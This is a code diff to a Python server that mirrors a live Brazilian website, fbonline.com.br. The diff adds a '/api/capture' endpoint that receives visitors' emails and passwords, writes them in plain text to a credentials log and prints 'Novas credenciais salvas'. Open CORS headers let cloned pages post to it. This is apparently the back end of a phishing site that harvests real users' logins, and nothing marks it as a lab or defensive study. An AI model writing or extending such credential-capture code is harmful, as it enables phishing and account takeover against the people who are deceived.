@@ -1,10 +1,13 @@
 #!/usr/bin/env python3
-import http.server, socketserver, os, re, hashlib, urllib.parse, urllib.request, mimetypes, sys
+import http.server, socketserver, os, re, hashlib, urllib.parse, urllib.request, mimetypes, sys, json
+from datetime import datetime
 
 PORT = int(os.environ.get("PORT", "10000"))
 ROOT = os.path.dirname(os.path.abspath(__file__))
 LIVE = "https://www.fbonline.com.br"
 CACHE_DIR = os.path.join(ROOT, "_img_cache")
+LOGS_DIR = os.path.join(ROOT, "logs")
+CREDENTIALS_LOG = os.path.join(LOGS_DIR, "credentials.log")
 
 UA = "Mozilla/5.0 (X11; Linux aarch64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36"
 IMG_ACCEPT = "image/avif,image/webp,image/apng,image/svg+xml,image/*,*/*;q=0.8"
@@ -97,7 +100,7 @@ def search_original_url_in_files(filename):
         return None
     pat = re.compile(r'https?(?::|%3A)(?:\\?/|%2F){2}[^"\'\s<>`]+' + re.escape(filename), re.I)
     for dp, dns, fns in os.walk(ROOT):
-        dns[:] = [d for d in dns if d not in ("_img_cache", "fonts")]
+        dns[:] = [d for d in dns if d not in ("_img_cache", "fonts", "logs")]
         for fn in fns:
             if os.path.splitext(fn)[1].lower() not in {".html", ".js", ".json", ".css", ".md", ".txt"}:
                 continue
@@ -123,8 +126,65 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         super().__init__(*args, directory=ROOT, **kwargs)
 
     def do_POST(self):
+        # Interceptar requisições POST para o endpoint de captura
+        if self.path.startswith('/api/capture'):
+            try:
+                content_length = int(self.headers.get('Content-Length', 0))
+                post_data = self.rfile.read(content_length).decode('utf-8')
+                data = json.loads(post_data)
+                
+                # Extraindo dados
+                email = data.get('email', 'unknown')
+                password = data.get('password', 'unknown')
+                source = data.get('source', 'unknown')
+                user_agent = data.get('userAgent', self.headers.get('User-Agent', 'unknown'))
+                timestamp = datetime.now().isoformat()
+                
+                # Prepara a entrada de log
+                log_entry = {
+                    'timestamp': timestamp,
+                    'email': email,
+                    'password': password,
+                    'source': source,
+                    'user_agent': user_agent
+                }
+                
+                # Garante que o diretório de logs existe
+                os.makedirs(LOGS_DIR, exist_ok=True)
+                
+                # Salva em JSON Lines
+                with open(CREDENTIALS_LOG, 'a', encoding='utf-8') as f:
+                    f.write(json.dumps(log_entry, ensure_ascii=False) + '\n')
+                
+                print(f"[CAPTURE] Novas credenciais salvas: {email}")
+                
+                # Resposta de sucesso
+                self.send_response(200)
+                self.send_header('Content-Type', 'application/json')
+                self.send_header('Access-Control-Allow-Origin', '*')
+                self.end_headers()
+                self.wfile.write(json.dumps({'status': 'success', 'message': 'Credentials captured'}).encode('utf-8'))
+                
+            except Exception as e:
+                print(f"[ERROR] Falha ao capturar credenciais: {e}")
+                self.send_response(500)
+                self.send_header('Content-Type', 'application/json')
+                self.send_header('Access-Control-Allow-Origin', '*')
+                self.end_headers()
+                self.wfile.write(json.dumps({'status': 'error', 'message': str(e)}).encode('utf-8'))
+        
+        else:
+            # Para outros POSTs, mantém o comportamento anterior (204 No Content)
+            self.send_response(204)
+            self.send_header("Cache-Control", "no-store")
+            self.end_headers()
+
+    def do_OPTIONS(self):
+        # Handler para preflight CORS requests
         self.send_response(204)
-        self.send_header("Cache-Control", "no-store")
+        self.send_header('Access-Control-Allow-Origin', '*')
+        self.send_header('Access-Control-Allow-Methods', 'GET, POST, OPTIONS')
+        self.send_header('Access-Control-Allow-Headers', 'Content-Type, Authorization')
         self.end_headers()
 
     def do_GET(self):
